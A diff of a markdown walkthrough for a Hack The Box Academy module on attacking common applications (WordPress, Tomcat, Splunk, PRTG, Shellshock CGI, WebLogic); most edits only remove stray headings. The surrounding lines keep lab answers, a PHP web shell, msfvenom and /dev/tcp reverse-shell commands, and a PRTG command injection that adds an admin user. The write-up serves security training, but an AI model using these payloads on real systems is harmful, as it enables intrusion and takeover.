@@ -70,9 +70,6 @@ we got:
 *_Figure 1.1 — Lab execution and output verification (Page 1)_*
 
 
-
-### folder
-
 > **Lab Question (Page 2)**: What does the header on the title page say when opening the aquatone_report.html page with a web browser? (Format: 3 words, case sensitive)
 >
 > **Flag / Answer**: `Pages by Similarity`
@@ -99,9 +96,6 @@ after that when running 'ls' we should have a file called 'aquatone':
 ![Figure 2.3 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/attacking-common-applications/p002_03.jpg)
 *_Figure 2.3 — Lab execution and output verification (Page 2)_*
 
-
-
-### For that we will run the following nmap command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -141,9 +135,6 @@ At the end of the running, we get the message:
 *_Figure 3.3 — Lab execution and output verification (Page 3)_*
 
 
-
-### So lets check it
-
 #### Technical Methodology & Exploit Execution:
 
 realpath aquatone_report.html
@@ -159,7 +150,6 @@ copy the full path on the URL and get the result:
 
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/attacking-common-applications/p004_03.png)
 *_Figure 4.3 — Lab execution and output verification (Page 4)_*
-
 
 
 ### Content Management Systems (CMS)
@@ -194,9 +184,6 @@ A graphic interface should open:
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/attacking-common-applications/p005_03.jpg)
 *_Figure 5.3 — Lab execution and output verification (Page 5)_*
 
-
-
-### Then – we Start the run
 
 On target URL, we set the vhost address as the target (with http:// of course),
 On word list we selected an arbitrary medium sized wordlist installed with the
@@ -260,9 +247,6 @@ the desired plugin would be displayed along with other plugins.
 *_Figure 7.4 — Lab execution and output verification (Page 7)_*
 
 
-
-### during the 'dirbuster' execution (tree view)
-
 > **Lab Question (Page 8)**: Find the version number of this plugin. (i.e., 4.5.2)
 >
 > **Flag / Answer**: `1.6.4`
@@ -283,7 +267,6 @@ When we get to the readme, we will look for the 'Stable tag' field:
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/attacking-common-applications/p008_02.jpg)
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
-
 
 
 ### Attacking WordPress
@@ -320,9 +303,6 @@ Here we can find 2 users: admin and doug.
 *_Figure 9.1 — Lab execution and output verification (Page 9)_*
 
 
-
-### daug password, we will use the command
-
 > **Lab Question (Page 10)**: Perform a login bruteforcing attack against the discovered user. Submit the user's password as the answer.
 >
 > **Flag / Answer**: `jessica1`
@@ -358,9 +338,6 @@ On the left side there is a menu, click on 'Appearance' and then 'Theme Editor':
 *_Figure 10.2 — Lab execution and output verification (Page 10)_*
 
 
-
-### And on the page we insert the command
-
 #### Technical Methodology & Exploit Execution:
 
 system($_GET[0]);
@@ -379,9 +356,6 @@ in this guide we shall cover both methods:
 ![Figure 11.3 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/attacking-common-applications/p011_03.jpg)
 *_Figure 11.3 — Lab execution and output verification (Page 11)_*
 
-
-
-### web interface
 
 web interface:
 we enter to the browser this url:
@@ -421,9 +395,6 @@ The answer is the last option.
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
 
 
-
-### curl
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -449,9 +420,6 @@ It worked.
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/attacking-common-applications/p013_03.jpg)
 *_Figure 13.3 — Lab execution and output verification (Page 13)_*
 
-
-
-### so we know where we are with the command
 
 > **Lab Question (Page 14)**: Following the steps in this section, obtain code execution on the host and submit the contents of the flag.txt file in the webroot.
 >
@@ -495,9 +463,6 @@ yes, it is: (r is displayed for all user classes, r is for read permissions)
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/attacking-common-applications/p014_03.jpg)
 *_Figure 14.3 — Lab execution and output verification (Page 14)_*
 
-
-
-### and when its on we will run the sequence of commands
 
 #### Technical Methodology & Exploit Execution:
 
@@ -545,7 +510,6 @@ case the Metasploit problem will be solved. As for now, use method 1 to get
 the answer.
 
 
-
 ### Joomla - Discovery & Enumeration
 
 > **Lab Question (Page 17)**: Fingerprint the Joomla version in use on http://app.inlanefreight.local (Format: x.x.x)
@@ -576,9 +540,6 @@ with the xml formatting version of 3.6 (extension schema))
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/attacking-common-applications/p017_02.png)
 *_Figure 17.2 — Lab execution and output verification (Page 17)_*
 
-
-
-### and then run the tool with the command
 
 > **Lab Question (Page 18)**: Find the password for the admin user on http://app.inlanefreight.local
 >
@@ -620,9 +581,6 @@ in the browser URL:
 *_Figure 18.1 — Lab execution and output verification (Page 18)_*
 
 
-
-### Upon login we see this interface
-
 The credentials we will enter are: admin:admin (the credentials are provided to
 us by the module guide), then – we log in.
 Upon login we see this interface:
@@ -639,9 +597,6 @@ Extensions→Templates→Styles
 ![Figure 19.3 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/attacking-common-applications/p019_03.jpg)
 *_Figure 19.3 — Lab execution and output verification (Page 19)_*
 
-
-
-### On the 'Styles' page, we scroll down a bit
 
 #### Technical Methodology & Exploit Execution:
 
@@ -665,9 +620,6 @@ the flag file was located 2 directories above the present working directory
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/attacking-common-applications/p020_03.jpg)
 *_Figure 20.3 — Lab execution and output verification (Page 20)_*
 
-
-
-### ../../flag_647xxx')
 
 #### Technical Methodology & Exploit Execution:
 
@@ -695,7 +647,6 @@ explicitly requested to use the directory traversal vulnerability exploit, I did
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/attacking-common-applications/p022_02.jpg)
 *_Figure 22.2 — Lab execution and output verification (Page 22)_*
-
 
 
 ### Drupal - Discovery & Enumeration
@@ -737,9 +688,6 @@ to create a user with administrative privileges.
 *_Figure 23.1 — Lab execution and output verification (Page 23)_*
 
 
-
-### Then we run it with the command
-
 #### Technical Methodology & Exploit Execution:
 
 python2.7 drupalgeddon.py -t http://drupal-
@@ -767,9 +715,6 @@ And we observe our user is an administrator.
 ![Figure 24.4 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-common-applications/p024_04.png)
 *_Figure 24.4 — Lab execution and output verification (Page 24)_*
 
-
-
-### Then we select 'modules'
 
 Then we select 'modules':
 
@@ -803,9 +748,6 @@ Then we go to 'basic page':
 *_Figure 25.6 — Lab execution and output verification (Page 25)_*
 
 
-
-### Then we enter on body this script
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -827,9 +769,6 @@ entire html content of the page, and not just the desired output:
 ![Figure 26.4 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/attacking-common-applications/p026_04.jpg)
 *_Figure 26.4 — Lab execution and output verification (Page 26)_*
 
-
-
-### For that we will run the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -856,7 +795,6 @@ required, but it wont take long.
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/attacking-common-applications/p027_02.jpg)
 *_Figure 27.2 — Lab execution and output verification (Page 27)_*
-
 
 
 ### Servlet Containers/Software Development
@@ -888,9 +826,6 @@ previous section, refer there by searching 'dirbuster'), you will find the path
 *_Figure 28.1 — Lab execution and output verification (Page 28)_*
 
 
-
-### we will get the following result
-
 Then run
 ```bash
 curl http://web01.inlanefreight.local:8180/manager/html |
@@ -908,7 +843,6 @@ of 'admin'. *
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-common-applications/p029_02.jpg)
 *_Figure 29.2 — Lab execution and output verification (Page 29)_*
-
 
 
 ### Attacking Tomcat
@@ -973,9 +907,6 @@ and we found that upon entering we are required to enter credentials:
 *_Figure 31.2 — Lab execution and output verification (Page 31)_*
 
 
-
-### And where we can deploy new applications
-
 So we enter the credentials we found on previous questions (tomcat:root):
 
 And then we Sign in.
@@ -996,13 +927,10 @@ And where we can deploy new applications:
 *_Figure 32.3 — Lab execution and output verification (Page 32)_*
 
 
-
-### after several seconds, we will get the output
-
 #### Technical Methodology & Exploit Execution:
 
 `msfvenom -p java/jsp_shell_reverse_tcp LHOST=<pwnbox IP>`
-LPORT=<listening port> -f war > backup.war
+LPORT=&lt;listening port> -f war > backup.war
 after several seconds, we will get the output:
 
 Lets confirm the output file backup.war exists:
@@ -1025,9 +953,6 @@ Then we go to home directory (or wherever else we have saved the file):
 *_Figure 33.4 — Lab execution and output verification (Page 33)_*
 
 
-
-### Once selected, we select deploy
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1049,9 +974,6 @@ us.
 ![Figure 34.4 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/attacking-common-applications/p034_04.jpg)
 *_Figure 34.4 — Lab execution and output verification (Page 34)_*
 
-
-
-### Upon clicking we get to this blank page
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1086,7 +1008,6 @@ cat /opt/tomcat/apache-tomcat-10.0.10/webapps/tomcat_flag.txt
 *_Figure 35.5 — Lab execution and output verification (Page 35)_*
 
 
-
 ### Jenkins - Discovery & Enumeration
 
 > **Lab Question (Page 36)**: Log in to the Jenkins instance at http://jenkins.inlanefreight.local:8000. Browse around and submit the version number when you are ready to move on.
@@ -1115,9 +1036,6 @@ Method 1: go to manage Jenkins on the left:
 *_Figure 36.2 — Lab execution and output verification (Page 36)_*
 
 
-
-### Then scroll down a bit and go to 'About Jenkins'
-
 Then scroll down a bit and go to 'About Jenkins':
 
 Where it is explicitly mentions the version.
@@ -1133,7 +1051,6 @@ Further down, we can observe the versions of various dependencies.
 
 ![Figure 37.3 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/attacking-common-applications/p037_03.png)
 *_Figure 37.3 — Lab execution and output verification (Page 37)_*
-
 
 
 ### Attacking Jenkins
@@ -1157,9 +1074,6 @@ that we will enter the url path '/script' for the script console:
 ![Figure 38.2 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/attacking-common-applications/p038_02.png)
 *_Figure 38.2 — Lab execution and output verification (Page 38)_*
 
-
-
-### for example
 
 We will use this chain of commands to obtain the information we need:
 
@@ -1192,7 +1106,6 @@ All we have to do is cat the flag:
 *_Figure 39.4 — Lab execution and output verification (Page 39)_*
 
 
-
 ### Infrastructure/Network Monitoring Tools
 
 > **Lab Question (Page 40)**: Enumerate the Splunk instance as an unauthenticated user. Submit the version number to move on (format 1.2.3).
@@ -1223,9 +1136,6 @@ and it takes us to a warning page:
 *_Figure 40.2 — Lab execution and output verification (Page 40)_*
 
 
-
-### and then 'About'
-
 Select 'Advance' and then 'Accept the Risk and Continue'.
 Then we get to the home page (dashboard) – in it select in the top right 'Help'
 and then 'About':
@@ -1237,7 +1147,6 @@ The version will be immediately be revealed:
 
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/attacking-common-applications/p041_02.jpg)
 *_Figure 41.2 — Lab execution and output verification (Page 41)_*
-
 
 
 ### Attacking Splunk
@@ -1273,9 +1182,6 @@ we need to enter the pwnbox IP and port 443 (https) where requested:
 *_Figure 42.3 — Lab execution and output verification (Page 42)_*
 
 
-
-### Then, we will use this command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1301,9 +1207,6 @@ Insert the tar.gz file created earlier, but don't upload yet.
 *_Figure 43.3 — Lab execution and output verification (Page 43)_*
 
 
-
-### When its done, we will obtain reverse shell
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1327,9 +1230,6 @@ the target machine:
 *_Figure 44.3 — Lab execution and output verification (Page 44)_*
 
 
-
-### Then, we locate and get the flag content
-
 Ok it says 'C:\Windows\system32' so we need to go back twice, then cd to loot.
 Then, we locate and get the flag content:
 
@@ -1338,7 +1238,6 @@ Then, we locate and get the flag content:
 
 ![Figure 45.2 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/attacking-common-applications/p045_02.jpg)
 *_Figure 45.2 — Lab execution and output verification (Page 45)_*
-
 
 
 ### PRTG Network Monitor
@@ -1387,9 +1286,6 @@ We will login with the credentials and get to the main dashboard:
 *_Figure 47.2 — Lab execution and output verification (Page 47)_*
 
 
-
-### Then we select 'add new notification'
-
 Next, we go to account settings - notification
 
 
@@ -1417,9 +1313,6 @@ For Program File, And
 ![Figure 48.4 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/attacking-common-applications/p048_04.png)
 *_Figure 48.4 — Lab execution and output verification (Page 48)_*
 
-
-
-### for Parameters, then we Save
 
 test.txt;net user prtgadm1 Pwn3d_by_PRTG! /add;net
 localgroup administrators prtgadm1 /add
@@ -1450,9 +1343,6 @@ When done, we run in our terminal the command to confirm user creation:
 *_Figure 49.4 — Lab execution and output verification (Page 49)_*
 
 
-
-### When its done, we will get the flag from the smb server
-
 #### Technical Methodology & Exploit Execution:
 
 get Users\Administrator\Desktop\flag.txt
@@ -1465,7 +1355,6 @@ get Users\Administrator\Desktop\flag.txt
 
 ![Figure 50.3 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/attacking-common-applications/p050_03.jpg)
 *_Figure 50.3 — Lab execution and output verification (Page 50)_*
-
 
 
 ### Reverse Shell Method
@@ -1499,9 +1388,6 @@ Make sure to change `<pwnbox-IP>` to attacker machine IP, and same with `<pwnbox
 ![Figure 51.4 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/attacking-common-applications/p051_04.png)
 *_Figure 51.4 — Lab execution and output verification (Page 51)_*
 
-
-
-### When the listener is active, run the notification
 
 Before we run it (with the same method) – we open netcat listener (make sure
 it is the same port as the port in the picture above)
@@ -1543,7 +1429,6 @@ methods: source1 and source2
 *_Figure 52.5 — Lab execution and output verification (Page 52)_*
 
 
-
 ### Management
 
 > **Lab Question (Page 53)**: Find your way into the osTicket instance and submit the password sent from the Customer Support Agent to the customer Charles Smithson .
@@ -1568,9 +1453,6 @@ when on sign-in page, sign in as agent:
 *_Figure 53.2 — Lab execution and output verification (Page 53)_*
 
 
-
-### It will take us to agent login interface
-
 It will take us to agent login interface:
 
 The module had provided us with the credentials: kevin@inlanefreight.local:
@@ -1592,9 +1474,6 @@ We get to Kevin tickets, there, go to users:
 *_Figure 54.3 — Lab execution and output verification (Page 54)_*
 
 
-
-### We observe Charles Smithson ticket, lets open it
-
 We observe Charles Smithson ticket, lets open it:
 
 We see he has a single ticket 'VPN password reset' under his name.
@@ -1608,7 +1487,6 @@ When opening it, scroll down and you will find the answer:
 
 ![Figure 55.3 — Lab execution and output verification (Page 55)](/assets/images/posts/htb-academy/attacking-common-applications/p055_03.png)
 *_Figure 55.3 — Lab execution and output verification (Page 55)_*
-
 
 
 ### Gitlab - Discovery & Enumeration
@@ -1638,9 +1516,6 @@ But upon inspecting the help page, we see nothing of worth:
 *_Figure 56.3 — Lab execution and output verification (Page 56)_*
 
 
-
-### So we opt to register an account
-
 So we opt to register an account:
 
 →
@@ -1666,9 +1541,6 @@ would be a good time to re-visit help:
 ![Figure 57.5 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/attacking-common-applications/p057_05.png)
 *_Figure 57.5 — Lab execution and output verification (Page 57)_*
 
-
-
-### On project page, select all and then inlanefriehgt dev
 
 > **Lab Question (Page 58)**: Find the PostgreSQL database password in the example project.
 >
@@ -1696,9 +1568,6 @@ As we look down
 *_Figure 58.3 — Lab execution and output verification (Page 58)_*
 
 
-
-### The phpunit_pgsql.xml file looks interesting
-
 The phpunit_pgsql.xml file looks interesting:
 
 We can immediately spot the 'postgres' database and the 'db_password'.
@@ -1708,7 +1577,6 @@ We can immediately spot the 'postgres' database and the 'db_password'.
 
 ![Figure 59.2 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/attacking-common-applications/p059_02.png)
 *_Figure 59.2 — Lab execution and output verification (Page 59)_*
-
 
 
 ### Attacking GitLab
@@ -1753,9 +1621,6 @@ script in it.
 *_Figure 60.2 — Lab execution and output verification (Page 60)_*
 
 
-
-### when we have a listener on, we run the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1788,7 +1653,6 @@ Now all we have to do is find and get the flag's content:
 
 ![Figure 62.1 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/attacking-common-applications/p062_01.jpg)
 *_Figure 62.1 — Lab execution and output verification (Page 62)_*
-
 
 
 ### Common Gateway Interfaces
@@ -1827,9 +1691,6 @@ the results we filtering for http status code 200 (SUCSESS)
 *_Figure 63.2 — Lab execution and output verification (Page 63)_*
 
 
-
-### in the browser URL
-
 now lets enter
 `http://<target-IP>:8080/cgi/welcome.bat`
 in the browser URL:
@@ -1858,9 +1719,6 @@ No output:
 *_Figure 64.4 — Lab execution and output verification (Page 64)_*
 
 
-
-### The end result
-
 We run the command set – someone removed the 'PATH' environment
 variable, required for many of the default cmd exe such as 'whoami'.
 So, we need to enter the whoami.exe path manually to the URL:
@@ -1886,9 +1744,6 @@ The end result:
 ![Figure 65.4 — Lab execution and output verification (Page 65)](/assets/images/posts/htb-academy/attacking-common-applications/p065_04.jpg)
 *_Figure 65.4 — Lab execution and output verification (Page 65)_*
 
-
-
-### we get this result
 
 > **Lab Question (Page 66)**: Enumerate the host, exploit the Shellshock vulnerability, and submit the contents of the flag.txt file located on the server.
 >
@@ -1922,9 +1777,6 @@ curl -H 'User-Agent: () { :; }; echo ; echo ; pwd' bash -s
 *_Figure 66.2 — Lab execution and output verification (Page 66)_*
 
 
-
-### We will inspect the directory with 'ls'
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1942,9 +1794,6 @@ where the 'pwd' was:
 ![Figure 67.3 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/attacking-common-applications/p067_03.jpg)
 *_Figure 67.3 — Lab execution and output verification (Page 67)_*
 
-
-
-### Lets see the listener
 
 ```bash
 curl -H 'User-Agent: () { :; }; /bin/bash -i >& /dev/tcp/<attacker-IP>/5656 0>&1' http://<target-IP>/cgi-bin/access.cgi
@@ -1964,7 +1813,6 @@ From here obtaining the flag is simply a matter of 'ls' and 'cat':
 
 ![Figure 68.3 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/attacking-common-applications/p068_03.jpg)
 *_Figure 68.3 — Lab execution and output verification (Page 68)_*
-
 
 
 ### Thick Client Applications
@@ -2004,9 +1852,6 @@ password but it did no good..
 *_Figure 69.4 — Lab execution and output verification (Page 69)_*
 
 
-
-### analysis
-
 dnSpy (.NET decompiler) tool also didn't help much so the next step was to
 dynamically analysis with process monitor.
 We will open process monitor, and enable the following filter:
@@ -2034,9 +1879,6 @@ Ok that's good enough,
 *_Figure 70.4 — Lab execution and output verification (Page 70)_*
 
 
-
-### Now we will inspect file system activity
-
 Now we will inspect file system activity:
 
 Ok let's inspect further the activity:
@@ -2060,12 +1902,7 @@ deletion from the folder first.
 *_Figure 71.3 — Lab execution and output verification (Page 71)_*
 
 
-
-### This is how it is done
-
 This is how it is done:
-
-
 
 
 And after we run the program again, we get these files within the 'Temp\2'
@@ -2083,9 +1920,6 @@ path:
 ![Figure 72.4 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/attacking-common-applications/p072_04.jpg)
 *_Figure 72.4 — Lab execution and output verification (Page 72)_*
 
-
-
-### click it and select 'edit'
 
 The 'F9A.tmp' is an empty file, lets check the 'FTA.bat' batch file, we will right
 click it and select 'edit':
@@ -2110,9 +1944,6 @@ Oracle.txt is some long base64 string:
 ![Figure 73.4 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/attacking-common-applications/p073_04.jpg)
 *_Figure 73.4 — Lab execution and output verification (Page 73)_*
 
-
-
-### Now let's inspect the PowerShell 'monta.ps1' script
 
 Now let's inspect the PowerShell 'monta.ps1' script:
 
@@ -2146,9 +1977,6 @@ Let's run the restart-service.exe:
 *_Figure 74.5 — Lab execution and output verification (Page 74)_*
 
 
-
-### Lets inspect the process with 'x64dbg'
-
 The inspection of process monitor didn't show anything interesting.
 Lets inspect the process with 'x64dbg':
 
@@ -2165,9 +1993,6 @@ There, we will check only 'exit breakpoint':
 ![Figure 75.3 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/attacking-common-applications/p075_03.jpg)
 *_Figure 75.3 — Lab execution and output verification (Page 75)_*
 
-
-
-### We go to memory map
 
 Then we go to file → open and then select our restart-service.exe:
 
@@ -2186,9 +2011,6 @@ Pay attention to the marked line:
 *_Figure 76.3 — Lab execution and output verification (Page 76)_*
 
 
-
-### *better explanation from the section
-
 Memory dump type map, with both read and write permission suggests it
 could be a place to store hard coded credentials
 *better explanation from the section:
@@ -2204,9 +2026,6 @@ We will dump the memory section to file:
 ![Figure 77.3 — Lab execution and output verification (Page 77)](/assets/images/posts/htb-academy/attacking-common-applications/p077_03.jpg)
 *_Figure 77.3 — Lab execution and output verification (Page 77)_*
 
-
-
-### Let's run strings64.exe on the file we just saved
 
 Let's run strings64.exe on the file we just saved:
 
@@ -2230,9 +2049,6 @@ a 'cleaned' version of the file were created as output (xxxx-cleaned.bin).
 *_Figure 78.4 — Lab execution and output verification (Page 78)_*
 
 
-
-### function
-
 that we can run on dnSpy – drag the cleaned.bin file to the dnSpy,
 and when done – observe the 'runas' folder ,open it and get to the Main
 function:
@@ -2244,9 +2060,6 @@ password field in line 20.
 ![Figure 79.1 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/attacking-common-applications/p079_01.jpg)
 *_Figure 79.1 — Lab execution and output verification (Page 79)_*
 
-
-
-### error
 
 > **Lab Question (Page 80)**: What is the IP address of the eth0 interface under the ServerStatus → Ipconfig tab in the fatty-client application?
 >
@@ -2282,9 +2095,6 @@ Lets try to connect again, but this time with Wireshark on:
 *_Figure 80.3 — Lab execution and output verification (Page 80)_*
 
 
-
-### We determine that with 'ipconfig'
-
 But which interface we select?
 We determine that with 'ipconfig':
 
@@ -2313,9 +2123,6 @@ Well as fatty-client is a jar file, we can extract it:
 *_Figure 81.4 — Lab execution and output verification (Page 81)_*
 
 
-
-### We will use PowerShell to determine
-
 #### Technical Methodology & Exploit Execution:
 
 We open the beans.xml file, line 13:
@@ -2335,9 +2142,6 @@ And 1. Delete the '1.RSA' and '1.SF' files
 *_Figure 82.3 — Lab execution and output verification (Page 82)_*
 
 
-
-### 2. in 'MANIFEST.MF' file keep
-
 #### Technical Methodology & Exploit Execution:
 
 jar -cmf .\META-INF\MANIFEST.MF fatty-client-new.jar *
@@ -2352,9 +2156,6 @@ which does creates the new 'fatty-client'new.jar' with a provided manifest file:
 ![Figure 83.3 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/attacking-common-applications/p083_03.jpg)
 *_Figure 83.3 — Lab execution and output verification (Page 83)_*
 
-
-
-### Login successful! Proceed with selecting 'OK'
 
 and we have 'fatty-client-new.jar' as output
 
@@ -2374,9 +2175,6 @@ Login successful! Proceed with selecting 'OK':
 ![Figure 84.4 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/attacking-common-applications/p084_04.jpg)
 *_Figure 84.4 — Lab execution and output verification (Page 84)_*
 
-
-
-### So lets inspect other options, such as FileBrowser
 
 We get to some blank screen and some options.
 We want the ServerStatus→ipconfig but unfortunately its disabled
@@ -2403,9 +2201,6 @@ Ok we have critical vulnerabilities in this application, lets go and find them.
 *_Figure 85.4 — Lab execution and output verification (Page 85)_*
 
 
-
-### on mail section we get 3 mails
-
 on mail section we get 3 mails:
 
 The interesting one is from Dave:
@@ -2424,9 +2219,6 @@ Attemping to do path traversal result with problem with parsing '/':
 ![Figure 86.3 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/attacking-common-applications/p086_03.png)
 *_Figure 86.3 — Lab execution and output verification (Page 86)_*
 
-
-
-### 'TOOLS' folder
 
 We will use JD-GUI (Java Decompiler) to fix that, we have one already in the
 'TOOLS' folder:
@@ -2450,9 +2242,6 @@ And we have this new zip file created:
 ![Figure 87.4 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/attacking-common-applications/p087_04.jpg)
 *_Figure 87.4 — Lab execution and output verification (Page 87)_*
 
-
-
-### And go to 'addActionListener'
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2478,9 +2267,6 @@ And go to 'addActionListener':
 *_Figure 88.5 — Lab execution and output verification (Page 88)_*
 
 
-
-### modify 'configs' to '..' in lines 372 and 374
-
 #### Technical Methodology & Exploit Execution:
 
 **TO BE COMPLETED**
@@ -2490,7 +2276,6 @@ And go to 'addActionListener':
 
 ![Figure 89.2 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/attacking-common-applications/p089_02.jpg)
 *_Figure 89.2 — Lab execution and output verification (Page 89)_*
-
 
 
 ### Miscellaneous Applications
@@ -2524,9 +2309,6 @@ The open port for our needs is 8500
 *_Figure 90.2 — Lab execution and output verification (Page 90)_*
 
 
-
-### Lets scan the port with -sV flag (service scan)
-
 Lets scan the port with -sV flag (service scan):
 ```bash
 nmap -p 8500 -sV -Pn <target-IP> --open
@@ -2552,9 +2334,6 @@ We enter the path in the URL:
 *_Figure 91.4 — Lab execution and output verification (Page 91)_*
 
 
-
-### We write the command
-
 #### Technical Methodology & Exploit Execution:
 
 searchsploit adobe coldfusion
@@ -2574,9 +2353,6 @@ searchsploit -p 50057
 ![Figure 92.2 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/attacking-common-applications/p092_02.jpg)
 *_Figure 92.2 — Lab execution and output verification (Page 92)_*
 
-
-
-### Reminder when modifying the parameters
 
 The URL displayed can be accessed here. And the python script in the URL field
 and Code field is identical.
@@ -2608,9 +2384,6 @@ Once the listener is running, we may run the script:
 *_Figure 93.4 — Lab execution and output verification (Page 93)_*
 
 
-
-### From here, simple whoami command would reveal the answer
-
 And on listener – we have a shell!
 
 From here, simple whoami command would reveal the answer:
@@ -2623,7 +2396,6 @@ From here, simple whoami command would reveal the answer:
 
 ![Figure 94.3 — Lab execution and output verification (Page 94)](/assets/images/posts/htb-academy/attacking-common-applications/p094_03.jpg)
 *_Figure 94.3 — Lab execution and output verification (Page 94)_*
-
 
 
 ### IIS Tilde Enumeration
@@ -2663,15 +2435,11 @@ sudo apt install ~/jdk-22_linux-x64_bin.deb
 *_Figure 95.2 — Lab execution and output verification (Page 95)_*
 
 
-
-### When done, update java configuration with the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
 sudo update-alternatives --config java
 ```
-
 
 
 Once we have the oracle, we install the IIS-ShortName-Scanner:
@@ -2720,9 +2488,6 @@ so words like transform, transport... will be picked by the 'egrep' command)
 *_Figure 97.2 — Lab execution and output verification (Page 97)_*
 
 
-
-### the output
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2736,7 +2501,6 @@ looking for paths with the extensions '.aspx', '.asp':
 
 ![Figure 98.2 — Lab execution and output verification (Page 98)](/assets/images/posts/htb-academy/attacking-common-applications/p098_02.jpg)
 *_Figure 98.2 — Lab execution and output verification (Page 98)_*
-
 
 
 ### Attacking LDAP
@@ -2780,7 +2544,6 @@ We got to the main page, with the powered by value right in front of us.
 *_Figure 100.2 — Lab execution and output verification (Page 100)_*
 
 
-
 ### Web Mass Assignment Vulnerabilities
 
 > **Lab Question (Page 101)**: We placed the source code of the application we just covered at /opt/asset-manager/app.py inside this exercise's target, but we changed the crucial parameter's name. SSH into the target, view the source code and enter the parameter name that needs to be manipulated to log in to the Asset Manager web application.
@@ -2816,7 +2579,6 @@ approval.
 
 ![Figure 102.1 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/attacking-common-applications/p102_01.jpg)
 *_Figure 102.1 — Lab execution and output verification (Page 102)_*
-
 
 
 ### Attacking Applications Connecting to Services
@@ -2868,9 +2630,6 @@ disassembled main:
 *_Figure 103.2 — Lab execution and output verification (Page 103)_*
 
 
-
-### Lets add break point at its address
-
 That would be SQLDriverConnect function call, and its address is 0x11b0.
 For the full address we can take from 'disas SQLDriverConnect':
 
@@ -2895,7 +2654,6 @@ credentials (UID and Password) – SA: N0tS3cr3t!
 
 ![Figure 104.3 — Lab execution and output verification (Page 104)](/assets/images/posts/htb-academy/attacking-common-applications/p104_03.jpg)
 *_Figure 104.3 — Lab execution and output verification (Page 104)_*
-
 
 
 ### Other Notable Applications
@@ -2935,9 +2693,6 @@ commands via the URL, so I also tried that manually – didn't work either.
 *_Figure 105.1 — Lab execution and output verification (Page 105)_*
 
 
-
-### among others – we have the '/console' path
-
 The succussing approach is using this Metasploit exploit of CVE-2020-14882 to
 get reverse shell.
 Let's cover the method further, first – we run 'gobuster' on the target machine
@@ -2966,9 +2721,6 @@ We see the version is 12.2.1.3.0 (a bit different than the nmap recognized
 *_Figure 106.3 — Lab execution and output verification (Page 106)_*
 
 
-
-### Metasploit (#the information between the # # are notes #)
-
 now that we know the exact version, we know the vulnerability to look for.
 That would be CVE-2020-14882 vulnerability, which exploits misconfiguration
 on the path (allows path traversal backward and with it run commands).
@@ -2983,14 +2735,14 @@ Metasploit (#the information between the # # are notes #):
 ```bash
 sudo mkdir -p /usr/share/metasploit-framework/modules/exploits/multi/http/
 ```
-# -p flag is to create the directory if it doesn't exists,
+\# -p flag is to create the directory if it doesn't exists,
 it will also create parents directory if required. #
 
 ```bash
 sudo mv exploit.rb /usr/share/metasploit-framework/modules/exploits/multi/http/
 weblogic_admin_handle_rce.rb
 ```
-# assuming the exploit.rb is the present working directory #
+\# assuming the exploit.rb is the present working directory #
 
 ```bash
 msfconsole # run Metasploit #
@@ -3011,9 +2763,6 @@ keep it.
 
 Lets run 'show options' to confirm everything is in order:
 
-
-
-### Now we are good to go, run 'exploit'
 
 #### Technical Methodology & Exploit Execution:
 
@@ -3036,7 +2785,6 @@ cat C:/Users/Administrator/Desktop/flag.txt
 
